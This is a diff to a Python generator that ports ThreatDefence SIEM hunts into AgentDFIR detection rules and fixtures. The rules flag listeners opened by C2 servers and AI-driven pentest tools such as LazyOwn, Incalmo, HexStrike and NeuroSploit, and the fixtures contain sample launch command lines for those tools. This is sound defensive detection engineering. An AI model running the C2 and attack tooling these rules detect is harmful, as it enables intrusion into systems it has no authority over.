+        u36("cyberstrikeai", "05-cyberstrikeai-console-on-your-network.kql:31-35",
+            'InitiatingProcessFileName in~ ("cyberstrike-ai", "cyberstrike-ai.exe")', [
+            rule("CYBERSTRIKEAI", "CyberStrikeAI listener (console or C2)", "MEDIUM", "T1588.002",
+                 {"lp": lp, "bin": fname("cyberstrike-ai", "cyberstrike-ai.exe")}, "lp and bin")],
+            [(["TD_SIEM_U36_CYBERSTRIKEAI"], [lst(0, 8080, "cyberstrike-ai", "./cyberstrike-ai", "/opt/CyberStrikeAI/cyberstrike-ai")]),
+             ([], [lst(0, 8080, "cyberstrike", "./cyberstrike", "/opt/CyberStrikeAI/cyberstrike")])]),
+        u36("h-pentest", "01-h-pentest-on-a-host.kql:27-32",
+            '(LocalPort == 5173 and InitiatingProcessCommandLine has "vite" and InitiatingProcessCommandLine has "0.0.0.0")', [
+            rule("H_PENTEST", "Possible H-Pentest API (uvicorn app.main:app on 8000) or console (vite on 0.0.0.0:5173) listening", "LOW", "T1588.002",
+                 {"web": [[c("port", ["num"], "8000"), c("cmdline", ["contains"], "uvicorn"), c("cmdline", ["contains"], "app.main:app")],
+                          [c("port", ["num"], "5173"), c("cmdline", ["contains"], "vite"), c("cmdline", ["contains"], "0.0.0.0")]]}, "web")],
+            [(["TD_SIEM_U36_H_PENTEST"], [lst(0, 8000, "python3", "python3 -m uvicorn app.main:app --host 0.0.0.0 --port 8000", py)]),
+             (["TD_SIEM_U36_H_PENTEST"], [lst(0, 5173, "node", "node node_modules/.bin/vite --host 0.0.0.0", "/usr/bin/node")]),
+             ([], [lst(0, 5173, "node", "node node_modules/.bin/vite --host 127.0.0.1", "/usr/bin/node", "127.0.0.1")])]),
+        u36("echidna", "01-echidna-server-on-a-host.kql:23-28", 'InitiatingProcessCommandLine has "bin/www"', [
+            rule("ECHIDNA", "Node bin/www listening on Echidna's ports 8888 or 8889", "LOW", "T1059.004",
+                 {"port": port("8888", "8889"), "tool": cmd("bin/www")}, "port and tool")],
+            [(["TD_SIEM_U36_ECHIDNA"], [lst(0, 8888, "node", "node ./bin/www", "/usr/bin/node")]),
+             ([], [lst(0, 3000, "node", "node ./bin/www", "/usr/bin/node")])]),
+        u36("ghostcrew-pentestagent", "03-ghostcrew-pentestagent-mcp-server-and-browser.kql:15-27",
+            r'matches regex @"pentestagent\s+mcp_server\s.*--type\s+sse"', [
+            rule("GHOSTCREW_PENTESTAGENT", "PentestAgent MCP server (mcp_server --type sse) listening", "MEDIUM", "T1071.001",
+                 {"lp": lp, "tool": [[c("cmdline", ["re"], r"pentestagent\s+mcp_server\s.*--type\s+sse")]]}, "lp and tool",
+                 desc="Upstream joins the listener's process id to the process event with this command line; the listener's own "
+                      "cmdline is that command line. Its InboundConnectionAccepted half needs the process and is not ported.")],
+            [(["TD_SIEM_U36_GHOSTCREW_PENTESTAGENT"], [lst(0, 8080, "pentestagent", "/opt/pa/.venv/bin/python /opt/pa/.venv/bin/pentestagent mcp_server --type sse", py)]),
+             ([], [lst(0, 8080, "pentestagent", "/opt/pa/.venv/bin/python /opt/pa/.venv/bin/pentestagent mcp_server --type stdio", py)])]),
+        u36("hermes", "04-hermes-consoles-telegram-and-exposed-results.kql:27-31", "LocalPort in (8878, 9119)", [
+            rule("HERMES", "Hermes web UI or dashboard listening on 8878 or 9119", "MEDIUM", "T1071.001",
+                 {"port": port("8878", "9119"), "tool": [[c("cmdline", ["re"], r"hermes|/\.hermes/")]]}, "port and tool")],
+            [(["TD_SIEM_U36_HERMES"], [lst(0, 9119, "python3", "/root/.hermes/venv/bin/python -m hermes dashboard", py)]),
+             ([], [lst(0, 9120, "python3", "/root/.hermes/venv/bin/python -m hermes dashboard", py)])]),
+        u36("hexstrike", "03-hexstrike-server-on-a-host.kql:31-36", 'LocalPort == 8888 and InitiatingProcessFileName startswith "python"', [
+            rule("HEXSTRIKE", "Python listening on port 8888, not Jupyter or TensorBoard (possible HexStrike server)", "LOW", "T1588.002",
+                 {"port": port("8888"), "python": fname_re(r"python[^/\\]*"),
+                  "notebook": cmd("jupyter", "ipykernel", "notebook", "jupyterlab", "voila", "tensorboard")}, "port and python and not notebook")],
+            [(["TD_SIEM_U36_HEXSTRIKE"], [lst(0, 8888, "python3", "python3 hexstrike_server.py", py)]),
+             ([], [lst(0, 8888, "python3", "python3 -m jupyter notebook --ip 0.0.0.0", py)])]),
+        u36("incalmo", "01-incalmo-c2-on-a-host.kql:24-29", 'InitiatingProcessCommandLine has "c2server.py" or DeviceName in (C2Devices)', [
+            rule("INCALMO", "Incalmo C2 server (c2server.py) listening on port 8888", "MEDIUM", "T1071.001",
+                 {"port": port("8888"), "tool": cmd("c2server.py")}, "port and tool",
+                 desc="The hunt's other alternative (any 8888 listener on a device that ran the C2) needs that device's process events and is not ported.")],
+            [(["TD_SIEM_U36_INCALMO"], [lst(0, 8888, "python3", "python3 incalmo/c2server/c2server.py", py)]),
+             ([], [lst(0, 8889, "python3", "python3 incalmo/c2server/c2server.py", py)])]),
+        u36("lazyown", "01-lazyown-on-a-host.kql:37-42", 'InitiatingProcessCommandLine has_any ("lazyc2.py", "lazyown_mcp.py")', [
+            rule("LAZYOWN", "LazyOwn C2 or MCP server listening", "MEDIUM", "T1071.001",
+                 {"lp": lp, "tool": cmd("lazyc2.py", "lazyown_mcp.py")}, "lp and tool",
+                 desc="The branch's c2.lazyown.org lookup is TD_DNS_QUERY_LAZYOWN_DNS_C2.")],
+            [(["TD_SIEM_U36_LAZYOWN"], [lst(0, 4444, "python3", "python3 lazyc2.py 4444 user pass", py)]),
+             ([], [lst(0, 4444, "python3", "python3 lazyown.py", py)])]),
+        u36("mcp-kali-server", "01-mcp-kali-server-on-a-host.kql:33-39", 'and (LocalPort == 5000 or InitiatingProcessCommandLine contains "--port")', [
+            rule("MCP_KALI_SERVER", "Python server.py listening on 5000 or a --port (possible MCP Kali Server)", "LOW", "T1588.002",
+                 {"lp": lp, "srv": [[c("cmdline", ["contains"], "server.py"), c("path", ["contains"], "python")]],
+                  "p5000": port("5000"), "flag": cmd("--port")}, "lp and srv and (p5000 or flag)")],
+            [(["TD_SIEM_U36_MCP_KALI_SERVER"], [lst(0, 5000, "python3", "python3 server.py --ip 0.0.0.0", py)]),
+             (["TD_SIEM_U36_MCP_KALI_SERVER"], [lst(0, 6000, "python3", "python3 server.py --port 6000", py)]),
+             ([], [lst(0, 6000, "python3", "python3 server.py --ip 0.0.0.0", py)])]),
+        u36("numasec", "01-numasec-on-a-host.kql:28-32", 'InitiatingProcessFileName in~ ("numasec", "numasec.exe")', [
+            rule("NUMASEC", "numasec API listening", "MEDIUM", "T1588.002", {"lp": lp, "bin": fname("numasec", "numasec.exe")}, "lp and bin",
+                 desc="Upstream labels a loopback address and a network address apart; the address column tells them apart here.")],
+            [(["TD_SIEM_U36_NUMASEC"], [lst(0, 8000, "numasec", "numasec serve", "/usr/local/bin/numasec", "127.0.0.1")]),
+             ([], [lst(0, 8000, "numa", "numa serve", "/usr/local/bin/numa", "127.0.0.1")])]),
+        u36("neurosploit", "01-neurosploit-on-a-host.kql:35-41",
+            '(LocalPort == 4173 and InitiatingProcessFileName in~ ("node", "node.exe") and InitiatingProcessCommandLine has "server.js")', [
+            rule("NEUROSPLOIT_CONSOLE", "node server.js listening on port 4173 (possible NeuroSploit console)", "LOW", "T1588.002",
+                 {"port": port("4173"), "node": fname("node", "node.exe"), "tool": cmd("server.js")}, "port and node and tool"),
+            rule("NEUROSPLOIT", "Listener opened by a neurosploit binary", "MEDIUM", "T1588.002",
+                 {"lp": lp, "bin": fname("neurosploit", "neurosploit.exe")}, "lp and bin")],
+            [(["TD_SIEM_U36_NEUROSPLOIT_CONSOLE"], [lst(0, 4173, "node", "node server.js", "/usr/bin/node")]),
+             ([], [lst(0, 4174, "node", "node server.js", "/usr/bin/node")]),
+             (["TD_SIEM_U36_NEUROSPLOIT"], [lst(0, 43001, "neurosploit", "neurosploit c2 daemon --port 0 --dir /tmp/ns", "/usr/local/bin/neurosploit")]),
+             ([], [lst(0, 43001, "neuro", "neuro daemon", "/usr/local/bin/neuro")])]),
+        u36("nyxstrike", "01-nyxstrike-on-a-host.kql:39-42", 'LocalPort == 8888 and InitiatingProcessCommandLine has "nyxstrike_server.py"', [
+            rule("NYXSTRIKE", "NyxStrike server listening on port 8888", "MEDIUM", "T1588.002",
+                 {"port": port("8888"), "tool": cmd("nyxstrike_server.py")}, "port and tool")],
+            [(["TD_SIEM_U36_NYXSTRIKE"], [lst(0, 8888, "python3", "python3 nyxstrike_server.py", py)]),
+             ([], [lst(0, 8889, "python3", "python3 nyxstrike_server.py", py)])]),
+        u36("openhack", "01-openhack-on-a-host.kql:48-52", 'LocalPort == 6969 and InitiatingProcessFileName has "openhack"', [
+            rule("OPENHACK", "OpenHack v2 dashboard listening on port 6969", "MEDIUM", "T1588.002",
+                 {"port": port("6969"), "bin": fname_re(r"[^/\\]*openhack[^/\\]*")}, "port and bin",
+                 desc="KQL has is a whole-term match; this matches openhack anywhere in the file name.")],
+            [(["TD_SIEM_U36_OPENHACK"], [lst(0, 6969, "openhack", "openhack dashboard", "/usr/local/bin/openhack")]),
+             ([], [lst(0, 6970, "openhack", "openhack dashboard", "/usr/local/bin/openhack")])]),
+        u36("pentest-agent-suite", "01-pentest-agent-suite-on-a-host.kql:42-46", 'ActionType == "ListeningConnectionCreated" and LocalPort == 9377', [
+            rule("PENTEST_AGENT_SUITE", "Listener on port 9377 (Camoufox REST server of Pentest Agent Suite)", "LOW", "T1588.002",
+                 {"port": port("9377")}, "port", desc="Upstream keys on the port alone.")],
+            [(["TD_SIEM_U36_PENTEST_AGENT_SUITE"], [lst(0, 9377, "python3", "python3 camoufox_server.py", py)]),
+             ([], [lst(0, 9378, "python3", "python3 camoufox_server.py", py)])]),
+        u36("pentest-harness", "01-pentest-harness-on-a-host.kql:29-33", 'ActionType == "ListeningConnectionCreated" and LocalPort == 2323', [
+            rule("PENTEST_HARNESS", "node listening on port 2323 (Pentest Harness web UI port)", "LOW", "T1588.002",
+                 {"port": port("2323"), "node": fname("node", "node.exe")}, "port and node")],
+            [(["TD_SIEM_U36_PENTEST_HARNESS"], [lst(0, 2323, "node", "node dist/web.js", "/usr/bin/node")]),
+             ([], [lst(0, 2323, "python3", "python3 -m http.server 2323", py)])]),
+        u36("pentestcode", "01-pentestcode-on-a-host.kql:37-42", 'where ActionType == "ListeningConnectionCreated" or LocalPort == 4096', [
+            rule("PENTESTCODE", "PentestCode server listening (4096 by default)", "MEDIUM", "T1588.002",
+                 {"lp": lp, "bin": fname("pentestcode", "pentestcode.exe")}, "lp and bin",
+                 desc="The branch's LocalPort == 4096 alternative also takes connection events, which a listening_ports row is not.")],
+            [(["TD_SIEM_U36_PENTESTCODE"], [lst(0, 4096, "pentestcode", "pentestcode serve", "/usr/local/bin/pentestcode", "127.0.0.1")]),
+             ([], [lst(0, 4096, "opencode", "opencode serve", "/usr/local/bin/opencode", "127.0.0.1")])]),
+        u36("pentesterflow", "01-pentesterflow-on-a-host.kql:21,34-39", "where InitiatingProcessFileName in~ (PfNames)", [
+            rule("PENTESTERFLOW", "PentesterFlow Burp bridge listening (127.0.0.1:9999 by default)", "MEDIUM", "T1588.002",
+                 {"lp": lp, "bin": fname("pentesterflow", "pentesterflow.exe", "pentesterflow-browser-mcp")}, "lp and bin",
+                 desc="The branch's LocalPort == 9999 alternative also takes connection events, which a listening_ports row is not.")],
+            [(["TD_SIEM_U36_PENTESTERFLOW"], [lst(0, 9999, "pentesterflow-b", "pentesterflow-browser-mcp",
+                                                 "/usr/local/bin/pentesterflow-browser-mcp", "127.0.0.1")]),
+             ([], [lst(0, 9999, "pentester", "pentester", "/usr/local/bin/pentester", "127.0.0.1")])]),
+        u36("vigilo", "01-vigilo-on-a-host.kql:35-40", 'LocalPort in (8080, 8081) and InitiatingProcessCommandLine has "src.webapi.main"', [
+            rule("VIGILO", "Vigilo API (src.webapi.main) listening on 8080 or 8081", "MEDIUM", "T1588.002",
+                 {"port": port("8080", "8081"), "tool": cmd("src.webapi.main")}, "port and tool")],
+            [(["TD_SIEM_U36_VIGILO"], [lst(0, 8080, "python3", "python3 -m src.webapi.main", py)]),
+             ([], [lst(0, 8082, "python3", "python3 -m src.webapi.main", py)])]),
+        u36("zerosecurity", "01-zerosecurity-on-a-host.kql:16-17,44-50",
+            'InitiatingProcessFileName in~ (ZeroImages) or InitiatingProcessCommandLine contains "0.js"', [
+            rule("ZEROSECURITY", "0security console listening on port 48123", "MEDIUM", "T1588.002",
+                 {"port": port("48123"),
+                  "bin": fname("0security", "0security-linux-x64", "0security-linux-arm64", "0security-darwin-arm64", "0security-windows-x64.exe",
+                               "0-linux-x64", "0-linux-arm64", "0-darwin-arm64", "0-windows-x64.exe"),
+                  "js": cmd("0.js")}, "port and (bin or js)",
+                 desc="Address 0.0.0.0 means server mode.")],
+            [(["TD_SIEM_U36_ZEROSECURITY"], [lst(0, 48123, "0security-linu", "0security-linux-x64 serve", "/usr/local/bin/0security-linux-x64")]),
+             (["TD_SIEM_U36_ZEROSECURITY"], [lst(0, 48123, "node", "node /opt/0/0.js", "/usr/bin/node")]),
+             ([], [lst(0, 48124, "0security-linu", "0security-linux-x64 serve", "/usr/local/bin/0security-linux-x64")])]),
+        u36("sapper-v2", "01-sapper-v2-on-a-host.kql:40-45", r'matches regex @"(^|[/\s])sapper(\.py)?\s(.*\s)?view\s(.*\s)?--serve"', [
+            rule("SAPPER_V2", "sapper-v2 board (sapper view --serve) listening", "MEDIUM", "T1059.004",
+                 {"lp": lp, "tool": [[c("cmdline", ["re"], r"(^|[/\s])sapper(\.py)?\s(.*\s)?view\s(.*\s)?--serve")]]}, "lp and tool")],
+            [(["TD_SIEM_U36_SAPPER_V2"], [lst(0, 8000, "python3", "python3 sapper.py view run1 --serve", py)]),
+             ([], [lst(0, 8000, "python3", "python3 sapper.py view run1", py)])]),
+        u36("virga", "01-virga-on-a-host.kql:14,33-39",
+            'where InitiatingProcessFileName in~ (VirgaBinaries) or InitiatingProcessFileName startswith "virga-server-"', [
+            rule("VIRGA", "Port opened by the Virga server (8443, 8080, 8444, 50012 by default)", "MEDIUM", "T1071.001",
+                 {"lp": lp, "bin": fname("virga-server", "virga-cli", "virga-mcp-stdio", "virga-server.exe", "virga-cli.exe"),
+                  "build": fname_re(r"virga-server-[^/\\]*")}, "lp and (bin or build)")],
+            [(["TD_SIEM_U36_VIRGA"], [lst(0, 8443, "virga-server", "./virga-server", "/opt/virga/virga-server")]),
+             (["TD_SIEM_U36_VIRGA"], [lst(0, 8443, "virga-server-li", "./virga-server-linux-amd64", "/opt/virga/virga-server-linux-amd64")]),
+             ([], [lst(0, 8443, "virga", "./virga", "/opt/virga/virga")])]),
+    ]
+
+    # U37: InboundConnectionAccepted branches keyed on the local port and a public peer
+    # alone, as a flow (EVE flow event or pcap stream; Zeek conn) to that port from
+    # outside %home_net%. The listening process is not on a flow record.
+    def u37(fw, ref, anchor, rid, title, attack, ports, desc, ip_in="198.51.100.7"):
+        suri = own(f"TD_SIEM_U37_{rid}_SURI", title + " (Suricata or pcap flow)", "MEDIUM", attack,
+                   {"product": "suricata", "category": "network"},
+                   {"flow": [[c("event_type", ["cased"], "flow")]], "typed": [[c("event_type", ["re"], ".")]],
+                    "port": [[c("dest_port", ["num"], *ports)]], "home": [[c("src_ip", ["cidr", "expand"], "%home_net%")]]},
+                   "(flow or not typed) and port and not home", None, desc=desc + " The EVE flow is not checked for a completed handshake.")
+        zeek = own(f"TD_SIEM_U37_{rid}_ZEEK", title + " (Zeek conn)", "MEDIUM", attack, {"product": "zeek", "category": "network"},
+                   {"port": [[c("id.resp_p", ["num"], *ports), c("conn_state", ["cased"], *ESTABLISHED)]],
+                    "home": [[c("id.orig_h", ["cidr", "expand"], "%home_net%")]]}, "port and not home", None, desc=desc)
+        p = int(ports[0])
+        return dict(unit="U37", ref=FSH + fw + "/sentinel/hunting/" + ref, anchor=anchor, rules=[suri, zeek], fixtures=[
+            ([suri["id"]], [ev(0, "flow", src_ip=ip_in, dest_ip="10.0.0.20", dest_port=p, flow={"pkts_toserver": 3, "state": "closed"})]),
+            ([], [ev(0, "flow", src_ip="10.0.0.9", dest_ip="10.0.0.20", dest_port=p, flow={"pkts_toserver": 3, "state": "closed"})]),
+            ([], [ev(0, "flow", src_ip=ip_in, dest_ip="10.0.0.20", dest_port=p + 1, flow={"pkts_toserver": 3, "state": "closed"})]),
+            ([zeek["id"]], [zk("conn", 0, id__orig_h=ip_in, id__resp_p=p, proto="tcp", conn_state="SF")]),
+            ([], [zk("conn", 0, id__orig_h="192.168.1.9", id__resp_p=p, proto="tcp", conn_state="SF")]),
+            ([], [zk("conn", 0, id__orig_h=ip_in, id__resp_p=p, proto="tcp", conn_state="S0")])])
+
+    out += [
+        u37("hermes", "03-carbonato-docker-worm-running-hermes.kql:32-39",
+            '(ActionType == "InboundConnectionAccepted" and LocalPort == 2375 and RemoteIPType == "Public")', "HERMES_DOCKER_API",
+            "Docker API port 2375 reached from outside the home network (Carbonato worm entry)", "T1610", ["2375"],
+            "The hunt's other half (one host connecting out to 2375 on 20 or more peers) is a count over outbound connections and is not ported here."),
+        u37("sage-mythic", "03-sage-mythic-phoenix-and-model-traffic-in-web-and-proxy-logs.kql:27-31",
+            'ActionType == "InboundConnectionAccepted" and LocalPort in (6006, 4317) and RemoteIPType == "Public"', "SAGE_PHOENIX",
+            "Connection to the Phoenix ports 6006 or 4317 from outside the home network (Sage)", "T1071.001", ["6006", "4317"],
+            "TensorBoard also uses 6006 and any OpenTelemetry collector 4317."),
+    ]
+    return out
+
+
+KQL_FIXTURES = "tests/kql/fixtures/"
+
+
+def kql_lines(rows, case):
+    """Upstream KQL test rows (tests/kql/README.md) as adapter lines: each table to
+    the record AgentDFIR reads for it. _ago (default 10m) sets the time."""
+    def ago(r):
+        v = r.get("_ago", "10m")
+        return 30 * 86400 - int(v[:-1]) * {"s": 1, "m": 60, "h": 3600, "d": 86400}[v[-1]]
+    out = []
+    for table, rs in sorted(rows.items()):
+        for r in rs:
+            r = {k: (str(v).replace("{case}", case) if isinstance(v, str) else v) for k, v in r.items()}
+            s = ago(r)
+            if table == "DeviceProcessEvents":
+                out.append(winx(s, 1, {"Image": r.get("FileName", ""), "CommandLine": r.get("ProcessCommandLine", ""), "User": r.get("AccountName", ""),
+                                       "ParentImage": r.get("InitiatingProcessFileName", "")}, computer=r.get("DeviceName", case), sysmon=True))
+            elif table == "DeviceFileEvents":  # Sysmon has no rename: a file renamed into a folder is created there
+                eid = {"FileCreated": 11, "FileModified": 11, "FileRenamed": 11, "FileDeleted": 23}[r["ActionType"]]
+                out.append(winx(s, eid, {"Image": r.get("InitiatingProcessFileName", ""), "TargetFilename": r["FolderPath"]},
+                                computer=r.get("DeviceName", case), sysmon=True))
+            elif table in ("W3CIISLog", "AGWAccessLogs", "AppServiceHTTPLogs"):
+                f = {"W3CIISLog": ("cIP", "csUriStem", "scStatus", "csMethod", "csUserAgent"),
+                     "AGWAccessLogs": ("ClientIp", "RequestUri", "HttpStatus", "HttpMethod", "UserAgent"),
+                     "AppServiceHTTPLogs": ("CIp", "CsUriStem", "ScStatus", "CsMethod", "UserAgent")}[table]
+                out.append(web(s, r[f[0]], r[f[1]], r.get(f[2], 200), (r.get(f[4]) or "-").replace("+", " "), r.get(f[3]) or "GET"))
+            else:
+                sys.exit(f"{case}: KQL table {table} has no mapping")
+    return out
+
+
+def kql_cases(td, unit, rel, rules, skip=None, differ=None):
+    """Every case of an upstream KQL fixture file: the port's rules (any of them)
+    must fire exactly when upstream expects the query to return the case, except
+    the cases in skip (not judged, with the reason) and differ (the port's known
+    difference, with the reason)."""
+    skip, differ, out = skip or {}, differ or {}, []
+    for n, line in enumerate((td / KQL_FIXTURES / rel).read_text(encoding="utf-8").splitlines(), 1):
+        d = json.loads(line)
+        if d["name"] in skip:
+            continue
+        want = d["expected"] != (d["name"] in differ)
+        out.append({"unit": unit, "case": f"{KQL_FIXTURES}{rel}:{n} {d['name']}", "any": rules, "expect": want,
+                    "upstream_expected": d["expected"], "lines": kql_lines(d["rows"], f"case{n}")})
+    names = {json.loads(l)["name"] for l in (td / KQL_FIXTURES / rel).read_text(encoding="utf-8").splitlines()}
+    if (set(skip) | set(differ)) - names:
+        sys.exit(f"{unit}: {rel} has no case {sorted((set(skip) | set(differ)) - names)}")
+    return out
+
+
+# Units this PR does not port, with the reason (inventory and the PR report).
+# GENERATE_FALSE: the join needs a step that matches ordinary records. Referenced
+# rules report on their own (6a: Sigma's generate is not modelled), so the port
+# would add a finding for every such record.
+GENERATE_FALSE = "needs Sigma correlation 'generate: false' (a referenced rule that does not report on its own): "
+SIEM_UNSUPPORTED = {
+    "U03": (BSH + "03-ai-agent-page-reader-next-to-attack-traffic.kql",
+            GENERATE_FALSE + "the attack side is any curl or python-requests request, which would report on every such request"),
+    "ZEEK-B-READER-ATTACK": (ZB + "page-reader-with-attack-traffic.zeek",
+                             GENERATE_FALSE + "the second step is any curl or python-requests request (tool_user_agents, main.zeek:44-46)"),
+    "U04": (BSH + "04-user-agent-family-burst-from-one-source.kql",
+            GENERATE_FALSE + "the family count needs one rule per user agent family, and the browser and other families match every request"),
+    "U07": (BSH + "07-azure-capability-checks-validate-sweeps-and-kudu-sign-ins.kql",
+            GENERATE_FALSE + "the steps are every PutBlob, PutBlockList and DeleteBlob"),
+    "U11": (BSH + "08-aws-credentials-used-at-machine-speed.kql",
+            GENERATE_FALSE + "the steps are every decrypted GetParameter and every SendCommand"),
+    "U17": (GSH + "04-server-calls-back-to-the-address-that-probed-it.kql",
+            GENERATE_FALSE + "the second step is every outbound connection"),
+    "ZEEK-B-CALLBACK": (ZB + "callback-to-prober.zeek", GENERATE_FALSE + "the second step is every outbound established connection"),
+    "U18": (GSH + "06-a-spray-that-ends-in-a-successful-sign-in.kql", GENERATE_FALSE + "the join needs every successful sign-in"),
+    "U19-fail-then-success": (GSH + "07-service-principal-secret-failures-then-success.kql",
+                              GENERATE_FALSE + "the failures-and-success branch needs every successful service principal sign-in; the three-principals branch is TD_SIEM_U19"),
+    "U38": (FSH + "artex/sentinel/hunting/23-norma-page-reads-and-the-enrichment-probe.kql",
+            GENERATE_FALSE + "hunt 23 needs every Go-http-client/1.1 GET, hunt 26 every successful sign-in, hunt 27 a count of 50 paths a day that ordinary visitors reach"),
+    "U41": (FSH + "artex/sentinel/hunting/04-application-reconnaissance-in-web-logs.kql",
+            GENERATE_FALSE + "the kind count needs one rule per marker kind, and source maps, runtime config, API documentation and account recovery requests are ordinary"),
+    "EVE-SUBDOMAINS": ("general/suricata-eve/eve_hunts.py",
+                       GENERATE_FALSE + "an own-selection correlation reads Raw only (6a item 4), so grouping by the derived QueryParent needs a referenced rule that matches every DNS query"),
+    "U44": (FSH + "hacksynth/sentinel/hunting/02-hacksynth-network-and-target-logs.kql",
+            "the authlog adapter keeps no fields of an sshd line in Raw (user, address and port are not readable by a rule), and the sshd and model API joins need 'generate: false'"),
+    "U45": (FSH + "virga/sentinel/hunting/04-executables-with-an-embedded-model-on-the-network.kql",
+            "keys on the executable's size (InitiatingProcessFileSize, FileSize over 1.5 GB); no AgentDFIR host adapter records a file size"),
+}
+
+
+def convert_siem(td, blobs, td_commit, valid_attack, version, attribution):
+    """The SIEM port pack, its fixtures and the upstream files it reads."""
+    rules, fixtures, uses = [], [], {}
+    for u in siem_ports(td):
+        path = u["ref"].split(":")[0]
+        if path not in blobs or u["anchor"] not in (td / path).read_text(encoding="utf-8"):
+            sys.exit(f"{u['unit']}: {u['ref']} no longer holds {u['anchor']!r}; re-port it")
+        ids = [r["id"] for r in u["rules"]]
+        uses.setdefault(path, {})[u["unit"]] = ids
+        for r in u["rules"]:
+            m = {"type": "fields"}
+            if r.get("ls"):
+                m.update(logsource=r["ls"], selections=r["sels"], condition=r["cond"])
+            if r.get("corr"):
+                m["correlation"] = r["corr"]
+            refs = [u["ref"]] + r.get("refs", [])
+            for x in r.get("refs", []):
+                p = x.split(":")[0]
+                if p not in blobs:
+                    sys.exit(f"{r['id']}: {x} is not an upstream file")
+                uses.setdefault(p, {}).setdefault(u["unit"], []).append(r["id"])
+            rules.append({"id": r["id"], "title": r["title"], "severity": r["sev"], "confidence": "low",
+                          "description": f"Hand port of ThreatDefence {u['ref']} (ledger unit {u['unit']}); the upstream logic is read as data and not run."
+                                         + (" " + r["desc"] if r.get("desc") else ""),
+                          "false_positive_notes": r.get("fp", "Upstream marks the hunt 'test and baseline before alerting'; check the matched records."),
+                          "mitre_attack": r["attack"] if r["attack"] in valid_attack else "",
+                          "references": [f"{REPO_URL}/blob/{td_commit}/{x.split(':')[0]}" for x in refs]
+                          + [f"git-blob:{blobs[x.split(':')[0]]}" for x in refs] + [f"upstream:{x}" for x in refs],
+                          "match": m})
+        for match, lines in u["fixtures"]:
+            if set(match) - set(ids):
+                sys.exit(f"{u['unit']}: fixture names a rule outside the unit: {sorted(set(match) - set(ids))}")
+            fixtures.append({"unit": u["unit"], "rules": ids, "match": sorted(match), "lines": lines})
+        for rid in ids:
+            mine = [f for f in fixtures if f["unit"] == u["unit"] and "match" in f]
+            if not any(rid in f["match"] for f in mine) or all(rid in f["match"] for f in mine):
+                sys.exit(f"{rid}: needs a fixture where it fires and one where it does not")
+        for k in u.get("kql", []):
+            kq = kql_cases(td, u["unit"], *k)
+            if not kq:
+                sys.exit(f"{u['unit']}: {k[0]} gave no cases")
+            uses.setdefault(KQL_FIXTURES + k[0], {}).setdefault(u["unit"], []).extend(k[1])
+            fixtures += kq
+    rules.sort(key=lambda r: r["id"])
+    pack = {"pack": SIEM_PACK, "version": version,
+            "attribution": dict(attribution, notice="Rules ported by hand from ThreatDefence SIEM hunts and analytics (KQL), Zeek scripts, Suricata rules and EVE hunts, under the MIT License. See THIRD_PARTY_NOTICES."),
+            "rules": rules}
+    return pack, b"".join(dump_line(f) for f in fixtures), uses
+
+
 def dump_line(obj):
     return (json.dumps(obj, ensure_ascii=True, sort_keys=True) + "\n").encode()
 
@@ -2522,6 +4077,10 @@ def main():
     if extra_dup:
         sys.exit(f"rule ID collision: {extra_dup}")
     suri_pack["rules"] += extra_rules
+    siem_pack, siem_fix, siem_uses = convert_siem(td, blobs, commit, valid_attack, version, pack["attribution"])
+    siem_dup = sorted({r["id"] for r in siem_pack["rules"]} & (taken | set(ids) | {r["id"] for r in suri_pack["rules"]}))
+    if siem_dup:
+        sys.exit(f"rule ID collision: {siem_dup}")
     for rel, rids in sorted(extra_uses.items()):
         cls, kind, _, _ = classify(rel)
         items[rel] = {"path": rel, "blob": blobs[rel], "class": cls, "kind": kind, "disposition": "partial",
@@ -2540,6 +4099,23 @@ def main():
         items[rel] = {"path": rel, "blob": blobs[rel], "class": cls, "kind": kind, "disposition": "partial",
                       "reason": "hand-ported or read as data into fields rules in rules/threatdefence-network.json (" + ", ".join(rids) + "); the upstream engine is not run",
                       "rule_ids": rids}
+    for rel, units in sorted(siem_uses.items()):
+        it = items.get(rel)
+        if it is None:
+            cls, kind, _, _ = classify(rel)
+            it = items[rel] = {"path": rel, "blob": blobs[rel], "class": cls, "kind": kind, "disposition": "partial",
+                               "reason": "hand-ported as data into rules in rules/threatdefence-siem.json; the upstream query or engine is not run",
+                               "rule_ids": []}
+        it["rule_ids"] = sorted(set(it.get("rule_ids", [])) | {r for ids in units.values() for r in ids})
+        it["siem_units"] = dict(sorted(units.items()))
+        for sid in list(it.get("native_unsupported", {})):  # natives the SIEM pack builds as correlations
+            if f"TD_SURI_{sid}_NATIVE" in it["rule_ids"]:
+                del it["native_unsupported"][sid]
+    for unit, (rel, why) in sorted(SIEM_UNSUPPORTED.items()):
+        if rel not in items:
+            cls, kind, disp, reason = classify(rel)
+            items[rel] = {"path": rel, "blob": blobs[rel], "class": cls, "kind": kind, "disposition": disp, "reason": reason}
+        items[rel].setdefault("siem_units_unsupported", {})[unit] = why
 
     for rel in tracked:
         if rel in items:
@@ -2581,6 +4157,8 @@ def main():
         "suricata": suri_counts,
         "network_extra": {"rules": len(extra_rules), "ja4_labels": len(ja4_doc["labels"])},
         "network_body_ports": len(body_rules),
+        "siem": {"rules": len(siem_pack["rules"]), "units": len({u for us in siem_uses.values() for u in us}),
+                 "units_unsupported": len(SIEM_UNSUPPORTED)},
     }
     inventory = {"upstream": {"repository": REPO_URL, "commit": commit, "commit_date": commit_date},
                  "dispositions": "supported | partial | partial:untested | unsupported | excluded",
@@ -2596,12 +4174,14 @@ def main():
         EXTRA_FIXTURES: b"".join(dump_line(e) for e in extra_fix),
         JA4_LABELS: dump(ja4_doc),
         PORT_FIXTURES: b"".join(dump_line(e) for e in body_fix),
+        "rules/" + SIEM_PACK + ".json": dump(siem_pack),
+        SIEM_FIXTURES: siem_fix,
     }
     # The pcaps and captures.jsonl are vendored unchanged as test data under
     # internal/endpoint/testdata/ (pcap reader, JA4 vectors).
     vendored = {p for p in tracked if p.endswith(".pcap")} | {"lab/tls-fingerprints/captures.jsonl"}
     consumed = sorted({it["path"] for it in sig} | {"LICENSE", "iocs/indicators.csv", "exposure/consoles.csv"}
-                      | {f"tests/sigma/fixtures/{s}.jsonl" for s in fixtures} | set(yara_ids) | set(suri_items) | vendored | set(extra_uses) | set(body_uses))
+                      | {f"tests/sigma/fixtures/{s}.jsonl" for s in fixtures} | set(yara_ids) | set(suri_items) | vendored | set(extra_uses) | set(body_uses) | set(siem_uses))
     lock = {
         "repository": REPO_URL, "commit": commit, "commit_date": commit_date, "license": "MIT",
         "generator": "tools/sigma-import/generate.py", "generator_version": GENERATOR_VERSION,
